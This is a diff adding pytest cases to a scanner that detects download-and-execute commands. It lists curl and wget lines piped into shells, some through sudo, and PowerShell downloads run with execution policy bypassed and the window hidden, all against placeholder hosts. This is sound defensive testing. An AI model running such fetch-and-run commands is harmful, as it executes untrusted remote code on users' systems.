@@ -618,3 +618,55 @@ def test_more_adversarial_shapes_scan_in_bounded_time(tool, tmp_path, capsys, bu
     started = time.perf_counter()
     scan_text(tool, capsys, tmp_path, text)
     assert time.perf_counter() - started < 5, "scan time grew faster than the input"
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "curl -sfL https://example.test/get | INSTALL_K3S_EXEC=server sh -",
+        "curl URL | NONINTERACTIVE=1 bash",
+        "curl -o- https://example.test/i | PROFILE=/dev/null bash",
+        "curl URL | A=1 B=2 bash",
+        "curl URL | env VERSION=1.2 bash",
+        "curl URL | sudo VERSION=1.2 bash",
+        "curl URL | sudo -E VERSION=1.2 bash -",
+        "wget -qO- URL | VERSION=1 sh",
+        "curl URL | VAR=1 python3 -",
+        'curl URL | VAR="a b" sh',
+        "curl URL | exec sh",
+        "curl URL | time sh",
+        "curl URL |\nbash",
+        "curl URL |\n  sudo bash -s",
+        "iwr https://example.test/a.ps1 -OutFile a.ps1; powershell -ExecutionPolicy Bypass .\\a.ps1",
+        "iwr https://example.test/a.ps1 -OutFile a.ps1; powershell -ep bypass -WindowStyle Hidden .\\a.ps1",
+    ],
+)
+def test_environment_assignments_and_wrappers_before_a_shell_are_reported(
+    tool, tmp_path, capsys, text
+):
+    code, report, _ = scan_text(tool, capsys, tmp_path, f"Run this:\n{text}\n")
+    assert code == 1, text
+    assert "download_execute" in rules(report), text
+
+
+@pytest.mark.parametrize(
+    "text",
+    [
+        "curl URL | VAR=1 cat",
+        "curl URL | jq .name",
+        "curl URL |\ncat",
+        "Use curl to fetch the file, then read it. Never pipe it to bash.",
+    ],
+)
+def test_pipes_into_other_programs_stay_clean(tool, tmp_path, capsys, text):
+    _, report, _ = scan_text(tool, capsys, tmp_path, f"Run this:\n{text}\n")
+    assert "download_execute" not in rules(report), (text, report)
+
+
+def test_assignment_chains_scan_in_bounded_time(tool, tmp_path, capsys):
+    import time
+
+    started = time.perf_counter()
+    scan_text(tool, capsys, tmp_path, "curl |" + " A=1" * 150000 + "\n")
+    scan_text(tool, capsys, tmp_path, "curl | " + "sudo -E " * 80000 + "\n")
+    assert time.perf_counter() - started < 5
